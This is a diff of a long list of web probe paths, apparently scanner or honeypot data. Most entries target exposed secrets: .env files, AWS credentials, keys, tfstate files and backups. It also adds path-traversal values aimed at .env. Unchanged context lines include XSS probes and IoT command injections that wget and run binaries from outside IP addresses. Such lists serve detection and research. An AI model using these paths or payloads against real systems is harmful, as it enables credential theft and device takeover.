@@ -36,8 +36,8 @@ web/.env
 frontend/.env
 _profiler/phpinfo
 server/.env
-.env.backup
 admin/.env
+.env.backup
 config.js
 security.txt
 www/.env
@@ -65,9 +65,9 @@ config.php.bak
 .kube/config
 api/.git/config
 client/.env
-mcp
 .svn/entries
 db.sql
+mcp
 old/.env
 .env.orig
 site.zip
@@ -76,11 +76,11 @@ dev/.env
 terraform.tfstate
 application.properties
 crm/.env
-sitemap.xml
 web.config
 package-lock.json
 package.json
 settings/.env
+sitemap.xml
 htdocs/.env
 v2/.env
 yarn.lock
@@ -118,14 +118,13 @@ mysql.sql
 secrets.env
 debug/default/view_panel=config
 server.js
-sse
 test
 app_dev.php/_profiler/open_file=app/config/parameters.yml
 demo/.env
 home/.env
-login
 project/.env
 sendgrid/.env
+sse
 .config.yaml
 API/.env
 _phpinfo=-1
@@ -137,7 +136,7 @@ base/.env
 env-config.js
 env.json
 info/
-mcp/
+login
 phpinfo/
 system/.env
 .env.example.php
@@ -152,12 +151,12 @@ config.dev.php
 config/.env.php
 configuration.json
 library/.env
+mcp/
 sendgrid/.env.php
 store/.env
 test/.env.php
 twilio/.env.php
 var/.env.local.php
-_
 api/v2/.env
 auth/.env
 aws.env
@@ -165,6 +164,7 @@ bot/.env
 data/.env
 server.key
 uploads/.env
+_
 administrator/.env
 aws.yml
 back/.env
@@ -172,12 +172,12 @@ bak/.env
 credentials.xml
 docs/.env
 requirements.txt
-developmentserver/metadatauploader
 services/.env
 bedrock.env
 beta/.env
 client_secrets.json
 crossdomain.xml
+developmentserver/metadatauploader
 download/.env
 saas/.env
 static/.env
@@ -1190,6 +1190,7 @@ app.config.json
 app.env
 app/.env.live
 app/.env.stage
+app/.env.swp
 app/phpinfo.php
 application-dev.yml
 apps/api/.env
@@ -1309,7 +1310,11 @@ vpntunnel
 vue/config.json
 web/.env.backup
 web/.env.development
+web/.env.live
+web/.env.prod
 web/.env.sample
+web/.env.save
+web/.env.test
 webfig/
 workplace/home.action
 wp-config.php-backup
@@ -1318,7 +1323,12 @@ wp/.env
 www.google.com:443
 www/.env.backup
 www/.env.development
+www/.env.dist
+www/.env.live
+www/.env.prod
 www/.env.sample
+www/.env.save
+www/.env.test
 xmldata_item=all
 .AWS_/credentials
 .amplifyrc
@@ -1466,7 +1476,6 @@ api_keys.env
 app.js.map
 app/.env.preprod
 app/.env.qa
-app/.env.swp
 app/.terraform/terraform.tfstate
 app/amplify.yaml
 app/amplify.yml
@@ -1798,14 +1807,10 @@ vendor/phpunit/phpunit/tests/_files/eval-stdin.php
 vod_installer/.env
 vpn
 vue/.env
-web/.env.live
 web/.env.preprod
-web/.env.prod
 web/.env.qa
-web/.env.save
 web/.env.stage
 web/.env.swp
-web/.env.test
 web/.env.uat
 web/config.php
 web_shell_cmd.gch
@@ -1818,20 +1823,15 @@ wp-includes/.env
 wrangler.toml
 www/.env.bak
 www/.env.dev
-www/.env.dist
 www/.env.example
-www/.env.live
 www/.env.local
 www/.env.old
 www/.env.preprod
-www/.env.prod
 www/.env.production
 www/.env.qa
-www/.env.save
 www/.env.stage
 www/.env.staging
 www/.env.swp
-www/.env.test
 www/.env.uat
 xml
 ztp/cgi-bin/handler
@@ -7525,6 +7525,7 @@ zmusic-frontend/.env
 .AWS_/credentials_v=18e621105e545ef6
 .DS_Store.env
 .DS_Store_v=18e621101243b16e
+.EXAMPLE.env
 ._/.env_v=18e62112d3cc282e
 ._backup.zip
 .action
@@ -7554,6 +7555,9 @@ zmusic-frontend/.env
 .aws/credentials_v=18e621127df578d3
 .aws/credentials_v=1_v=18e62113cd663050
 .aws/credentials_v=OWefw_v=18e62113c4d8f17a
+.aws/env.env
+.aws/ses.env
+.aws/sns.env
 .azure/openai.json_v=18e62111e2c02891
 .backup.tar.gz
 .bash_history_v=18e621101808e257
@@ -7608,6 +7612,7 @@ zmusic-frontend/.env
 .env%3F
 .env-access-log
 .env-access.log
+.env-acl.log
 .env-admin-panel.env
 .env-anaconda
 .env-apache.conf
@@ -7618,13 +7623,20 @@ zmusic-frontend/.env
 .env-auth.env
 .env-aws.log
 .env-boilerplate
+.env-bot.env
 .env-brute-force
+.env-builder.env
 .env-cd.conf
 .env-cert.pem
+.env-certificate
 .env-ci.conf
+.env-compose.log
 .env-cookie-settings
 .env-cors.log
+.env-country.env
+.env-crawler.env
 .env-cron.log
+.env-db.conf
 .env-debug.dump
 .env-dev-vars
 .env-dev.conf
@@ -7651,7 +7663,10 @@ zmusic-frontend/.env
 .env-logging.conf
 .env-logs.env
 .env-mail.log
+.env-mailgun
+.env-metrics
 .env-mongodb.conf
+.env-monitor
 .env-node.log
 .env-security-headers
 .env-snapshot.env
@@ -7681,6 +7696,7 @@ zmusic-frontend/.env
 .env.config._
 .env.copy.dev
 .env.credentials.ini
+.env.debug_development
 .env.dev_v=18e6211237b923bd
 .env.development.old
 .env.development.orig
@@ -7690,6 +7706,7 @@ zmusic-frontend/.env
 .env.dist2026
 .env.dist_v=18e62112f7e2d40d
 .env.email_api
+.env.example-prod
 .env.example-sail
 .env.example.2
 .env.example.inactive
@@ -7714,6 +7731,7 @@ zmusic-frontend/.env
 .env.payment
 .env.prod.bak
 .env.prod.env
+.env.prod.js
 .env.prod.json
 .env.prod.mail
 .env.prod_v=18e6211232b28683
@@ -8005,6 +8023,7 @@ WEB-INF/classes/application.properties_v=18e6211ce2d00e2b
 WEB-INF/classes/application.yml_v=18e6211ceaff9814
 Web.Debug.config_v=18e6211353bfca06
 Web.Release.config_v=18e6211353242fe3
+Web/debug/default/.env
 WuEL
 _%64%65%62%75%67/%64%65%66%61%75%6c%74/%76%69%65%77_v=zRi8W
 _%64%65%62%75%67/%64%65%66%61%75%6c%74_v=5RVIN
@@ -8053,6 +8072,7 @@ _flight
 _id=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3E1
 _inc=../../../../.env
 _keyword=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
+_load=../../../../.env
 _login
 _middleware
 _name=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
@@ -8070,6 +8090,7 @@ _next/static/chunks/manifest.json
 _next=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 _nodes
 _page=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3E1
+_path=../../../../.env
 _phpinfo.php_v=18e6211228dca4a1
 _phpinfo=1_v=18e621122da8e9eb
 _pp=env_v=NMDDG
@@ -8083,6 +8104,7 @@ _profiler/phpinfo_v=18e621122df9f3e6
 _q=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 _query=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 _query=SELECT%20version%28%29
+_read=../../../../.env
 _redirect=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
 _redis
 _ref=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
@@ -8098,6 +8120,7 @@ _staging/
 _test
 _test/
 _url=%22%22%3E%3Ch1%3EWBM-XSS-PROBE%3C/h1%3Etest
+_view=../../../../.env
 _watcher/_query/watches
 _wdt
 _wdt/
@@ -8124,6 +8147,7 @@ admin.pl
 admin.shtml
 admin/%252eenv
 admin/.env.aws
+admin/.env.credentials
 admin/.env.crt
 admin/.env.db
 admin/.env_example
@@ -8133,6 +8157,7 @@ admin/.env_priv
 admin/.env_v=18e62111a4e619d9
 admin/api/v1/auth/init-password-hash
 admin/auth/login
+admin/config/.env.prod
 admin/config_v=18e62111261de63a
 admin/controllers/merchant.js_v=18e6211c8eb8a4d6
 admin/controllers/partner.js_v=18e6211c8fdb2261
@@ -8186,6 +8211,7 @@ api-docs%252ejson
 api-docs.json
 api-docs_v=18e6211c9703a6df
 api-gateway/.env.bak
+api-gateway/.env.local
 api.tar.gz
 api.zip
 api/.env.admin
@@ -8196,6 +8222,7 @@ api/.env.eski
 api/.env.live
 api/.env.local_v=18e6211f623a021f
 api/.env.orig
+api/.env.pem
 api/.env.production_v=18e6211f634827d5
 api/.env.smtp
 api/.env.token
@@ -8203,6 +8230,7 @@ api/.env/.env.example
 api/.env/api/phpinfo
 api/.env/cgi-bin/.env
 api/.env/client/.env
+api/.env/download/.env
 api/.env/gists/cache
 api/.env/info
 api/.env/library/.env
@@ -8211,11 +8239,13 @@ api/.env/redmine/.env
 api/.env/sendgrid.env
 api/.env/shared/.env
 api/.env/uploads/.env
+api/.env/wp-admin/.env
 api/.env_1.bak
 api/.env_v=18e6211251773c7e
 api/.envrc
 api/2.0/mlflow/experiments/list
 api/2.0/mlflow/registered-models/list
+api/API/.env
 api/actuator
 api/admin
 api/admin/.env
@@ -8275,11 +8305,13 @@ api/shared/.env_v=18e62111871b4846
 api/shared/config.env_v=18e6211183b12856
 api/shared/config/.env_v=18e62111851a9e11
 api/shared/config/config.env_v=18e62111846e8ade
+api/source/.env
 api/status
 api/statuses
 api/swagger
 api/swagger.json
 api/swagger.json_v=18e6211cb92db843
+api/test.env
 api/user
 api/v0/run_sql_id=probe_sql=SELECT+1
 api/v1/auth/status
@@ -8316,9 +8348,12 @@ app.tar.gz
 app.tgz
 app.zip_v=18e6211c779dd2d7
 app/
+app/.env.aws
 app/.env.conf
 app/.env.config
+app/.env.crt
 app/.env.local_v=18e6211f50592078
+app/.env.log
 app/.env.production_v=18e6211f5e6a06d2
 app/.env.smtp
 app/.env.token
@@ -8330,6 +8365,7 @@ app/config.py_v=18e6211fb0fcfa30
 app/config/environment.php
 app/config/mail.php
 app/config/parameters.yml_v=18e6211cbc155483
+app/env/.env
 app/etc/config.php
 app/http/.env
 app/jobs/.env
@@ -8337,11 +8373,13 @@ app/konfig/.env
 app/login
 app/logs/prod.log
 app/mail/.env
+app/notifications/.env
 app/rules/.env
 app/settings.py_v=18e6211fae9d9c5b
 app/storage/logs/laravel.log_v=18e6211e0e793880
 app_dev.php/_profiler/phpinfo_v=18e62112260a92f1
 apple-touch-icon.png
+applepay/token_map.env
 application%252eyml
 application-dev.properties_v=18e6211cbf4fcb02
 application-dev.yml_v=18e6211cbcb6ec10
@@ -8429,16 +8467,20 @@ aws-ses.env.js
 aws.yml_v=18e6211172f7caeb
 aws/.env.development
 aws/.env.local
+aws/.env.ses
 aws/.env_v=18e6211f7d10da3f
 aws/config
 aws/config/.env.rules
 aws/credentials_v=18e621107cbae323
+aws/dms/.env.endpoints
 aws/ec2/.env.userdata
 aws/ecr/.env.scanning
 aws/ecs/.env.taskdef
+aws/health/.env.events
 aws/sam/.env.template
 aws/secret.env
 aws/vmware/.env.sddc
+aws/xray/.env.segments
 aws_config.php
 aws_config.properties
 aws_config.py
@@ -8481,6 +8523,7 @@ backup.tar_v=18e6211ca859123f
 backup.zip.bak_v=18e6211c5140165f
 backup.zip_v=18e6211cab1d25c9
 backup/%2eenv_v=uWddx
+backup/.env_
 backup/.env_v=18e6211ee36f4c0c
 backup/.env_v=uWddx
 backup/.git/reconx-1e4ef040a4c2
@@ -8498,6 +8541,8 @@ backups/.env.staging
 backups/.env_v=18e6211ee36474af
 backups/db.sql.gz
 backups/site.tar.gz_v=ugpvm
+bak/.env.backup
+bak/.env.bak
 bak/.env.prod
 bak/phpinfo.php
 banking/api_keys.env
@@ -8539,6 +8584,7 @@ build.tar.gz
 build.zip
 build/%2eenv_v=13EMu
 build/asset-manifest.json
+build/config/.env.prod
 build/js
 build/js/
 build/manifest.json
@@ -8581,6 +8627,7 @@ chunks/
 ci.zip
 ci/%252eenv
 ci/.env.local
+ci/.env.prod
 ci/.env_v=z0emT
 claude-config.json_v=18e62111eee00b8b
 claude/.env_v=18e62111d626ddea
@@ -8610,6 +8657,7 @@ computeMetadata/v1/
 computer/_master_/script
 conf.php
 conf/.env_v=18e6211241816eba
+conf/aws.env
 config%252ephp_
 config%2ejson_v=aCUoy
 config.backup
@@ -8649,6 +8697,7 @@ config/application.properties_v=18e6211cdd508cf2
 config/application.rb_v=18e6211fe94f43a1
 config/application.yml_v=18e62111214217c0
 config/aws.yml_v=18e621116dd336ab
+config/aws/secrets.env
 config/azure-openai.json_v=18e62110e9e42660
 config/bedrock.json_v=18e62110e3c33c3a
 config/claude.json_v=18e62110f50c1774
@@ -8688,6 +8737,7 @@ config/openai.yaml_v=18e62110de1afc1f
 config/openrouter.json_v=18e62110e3332ae0
 config/perplexity.json_v=18e621108682268b
 config/production.json_v=18e6211c0a708cea
+config/production/.env
 config/queue.php
 config/replicate.json_v=18e621108da1113c
 config/runwayml.json_v=18e6211090447234
@@ -8735,6 +8785,7 @@ controllers/settings.js_v=18e6211c9461fd05
 controlpanel
 core/.env.aws
 core/.env.crt
+core/.env.db
 core/.env.dev
 core/.env.key
 core/.env.log
@@ -8771,6 +8822,7 @@ cugc066buj57v6
 customer/account/create/
 customer/account/login/
 cve202615748/
+cypress/.env
 d1ttcohxtjlfrn
 d5bndzs0suoeqb
 daemon/%2eenv_v=cmVKy
@@ -8823,10 +8875,19 @@ design/assets/js/util.js/.env
 desktop/.env
 dev
 dev.zip
+dev/.env.BAK
+dev/.env.aws
+dev/.env.bkp
 dev/.env.conf
+dev/.env.crt
 dev/.env.eski
+dev/.env.gcp
+dev/.env.key
 dev/.env.live
+dev/.env.log
+dev/.env.new
 dev/.env.orig
+dev/.env.pem
 dev/.env.save
 dev/.env.smtp
 dev/.env.test
@@ -8838,6 +8899,7 @@ development/.env_v=18e62111ad3564f8
 developmentserver/metadatauploader_CONTENTTYPE=MODEL_CLIENT=1
 device.rsp_opt=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=wget+http%3A%2F%2F94.26.106.220%2Fbullshi
 device.rsp_opt=sys_cmd=___S_O_S_T_R_E_A_MAX____mdb=sos_mdc=cd%20%2Ftmp%3Brm%20arm7%3B%20wget%20http%3A%2F%2F45.198.224.89%2Farm7%3B%20chmod%20777%20%2A%3B%20.%2Farm7%20dvr
+devops/aws/.env.secret
 disclaimer.php/.env
 dist.tar.gz
 dist/js
@@ -8861,6 +8923,7 @@ docker-compose.yml_v=18e6211044b8d1eb
 docker/.env_v=18e62112789f358c
 docker/app/.env_v=18e6211279ef5584
 docker/laravel/.env
+docker_env.env.example
 dockerfiles/sample.env
 docroot/.env
 docs.zip
@@ -8923,6 +8986,7 @@ expu080xuc1f3r
 extlib/.env
 extlib/.env_v=oiZjn
 f4161vocswe7i0
+f9n77y8bsbqsr5
 fastapi/.env.uvicorn
 feed/.env
 feedback/
@@ -8953,6 +9017,7 @@ frontend/.env.sample
 frontend/.env_v=18e6211f31fc249a
 frontend_dev.php/_
 fucpms8rb50ywr
+functions/.env.default
 functions/.env_v=18e6211f7dd860d6
 functions/v1/
 g8er3c5osyyx5t
@@ -9159,6 +9224,7 @@ kmonbasezdfbeae473
 konkurs/.env
 ktkszsz/.env
 ktvywdcald76mj
+kubeflow/.env.pipeline
 kubernetes/deployment.yaml_v=18e6211fa1dbba83
 kva4pspfnz1wp1
 kyc/.env.bak
@@ -9174,6 +9240,7 @@ laradock/docker-compose.yml
 laravel.tar.gz
 laravel.zip
 laravel/.env_v=18e6211277a709e7
+laravel/bootstrap/.env
 laravel/core/.env_v=18e6211276638bbd
 laravel/info.php_v=18e6211cc2f10c01
 latest/meta-data/
@@ -9291,6 +9358,7 @@ menu.jhtml
 menu.jsp
 menu.pl
 menu.shtml
+merchant/settings.env
 mesh/servlet/mesh.webadmin.MESHAdminServlet_requestedAction=login
 message/.env
 messages/%2eenv_v=8FAKR
@@ -9560,6 +9628,7 @@ public/js/
 public/js/config.js
 public/js/main.js_v=18e6211124fc5227
 public_html.zip_v=18e6211c4f78a560
+pubsub/config.env
 pulse
 pulumi.yaml
 push/%252eenv
@@ -9576,6 +9645,7 @@ queues/.env
 quote/
 r09pfxa2iztjq3
 rails.zip
+rails/config/.env
 rails/info/routes
 railway.json_v=18e6211e43f3c946
 rb0wve4pioi4if
@@ -9584,6 +9654,8 @@ rdweb/
 react
 react.zip
 react/
+react/config/.env
+readme_files/.env
 reconx-646de297d382
 reconx-cf19e009375d
 recordings/
@@ -9664,12 +9736,16 @@ secrets.yaml_v=nrqOz
 secrets.yml_v=18e62110843f307a
 secrets/%2eenv_v=ymR4P
 secrets/.env_v=18e6211fbfda72a4
+secrets/dist/.env
+secrets/prod/.env
+secrets/token.env
 secure/.env.prod
 secured/phpinfo.php_v=18e6211235e44c04
 security/%2eenv_v=2a8Sb
 security/.env_v=2a8Sb
 seed.txt
 seed/.env
+sendgrid.env.json
 server-info%252ephp
 server-info%2ephp_v=cWlUS
 server-info.php_v=18e62111ef76c3cb
@@ -9748,6 +9824,8 @@ shell_cd+/tmp_wget+-q+http://127.0.0.1/a3f8d2/kaizen.mips+-O+.k__chmod+777+.k__.
 site-backup.zip_v=18e6211c4ee12c48
 site.zip_v=18e6211c5dadc151
 site/.env_v=18e6211266a83631
+site/config/.env.test
+site/config/.env.yaml
 site/env
 site/wp-includes/wlwmanifest.xml
 site_2025.zip
@@ -9761,6 +9839,7 @@ sms.py_v=18e62111c50cfaba
 soap.cgi_service=WANIPConn1
 socket/.env
 socketio/.env
+solidity/.env.hardhat
 sonicui/12.0/login/
 source.tar.gz
 source/%2eenv_v=6dGBP
@@ -9768,6 +9847,7 @@ sources.zip
 soy-un-test-1793109733
 spa/backend/.env
 sparkpost.env
+spinnaker/.env.canary
 spring.zip
 sql/backup.sql.gz
 src
@@ -9874,6 +9954,7 @@ swagger.json_v=18e6211119f3c6f5
 swagger/index.html_v=18e6211c90c89288
 swagger/v1/swagger.json_v=18e6211c908e7662
 swagger/v2/swagger.json
+swiftui/.env.xcconfig
 symfony.tar.gz
 symfony.zip
 symfony/_profiler
@@ -9913,6 +9994,7 @@ test/.env.log
 test/.env.old
 test/.env.pem
 test/.env_v=hGAf9
+test/integration/.env
 test/wp-content/plugins/dzs-videogallery/class_parts/.env
 test/wp-content/plugins/mm-plugin/inc/vendors/.env
 test/wp-includes/wlwmanifest.xml
@@ -9923,6 +10005,7 @@ tile.vf_style=68_size=2_scale=0_v=20199166_z=15_x=17874_y=11362_vertical_datum=w
 tile.vf_style=68_size=2_scale=0_v=20282750_z=15_x=17874_y=11362_vertical_datum=wgs84_vlang=en_preflight=2_accessKey=1795354979_4519452288174377600_%2F_ZYKE4ZmcrS3%2BocMlDE1UGt1hE50%2BiSoM3h0EU3hTMds%3D
 tls/.env
 tmp/%2eenv_v=G5ceu
+tmp/.env.config
 tmp/.env_v=G5ceu
 tmp/backup.zip
 tmp/site.zip
@@ -9943,6 +10026,7 @@ tx28om478qijox
 u12qjfws7a237a
 uh30sys4caicyz
 ui/.env_v=LhWTL
+unreal/.env.blueprint
 unw6rjlir39n7o
 update/.env_v=BvJu4
 update/picture.cgi
@@ -9951,6 +10035,9 @@ upload/
 upload/%252eenv
 upload/.env.1
 upload/.env.2
+upload/.env.aws
+upload/.env.bak
+upload/.env.crt
 upload/.env.dev
 upload/.env.gcp
 upload/.env.key
@@ -9963,6 +10050,7 @@ uploads/%2eenv_v=enDsu
 uploads/backup.tar.gz
 uploads/backup.zip
 upnp/control/basicevent1
+user-api/.env
 user/%2eenv_v=g13dF
 user/config/config.js_v=18e6211cb0b568e3
 user/controllers/index.js_v=18e6211c94327d8b
@@ -10005,6 +10093,7 @@ var/aws/ses.env
 var/backup.zip
 var/log/app/error.log_v=18e6211e0eab4ed1
 var/log/laravel.log_v=18e6211e2a8cd340
+variables.env
 variables.tf
 vault.json_v=18e6211db49c3f38
 vendor/%2eenv_v=35Nhb
@@ -10025,6 +10114,7 @@ vite.config.js_v=18e6211f8cd26cd0
 voyage/.env_v=18e62112512690cd
 vue
 vue-heroes/.env
+vue-heroes/begin/.env
 vue.zip
 vue/
 wallet.txt
@@ -10035,6 +10125,7 @@ web/.env_v=18e6211187153d92
 web/api/config.js
 web/config.js
 web/debug/default/view
+web/html/.env
 web/wp-includes/wlwmanifest.xml
 web_2024.zip
 webclient/
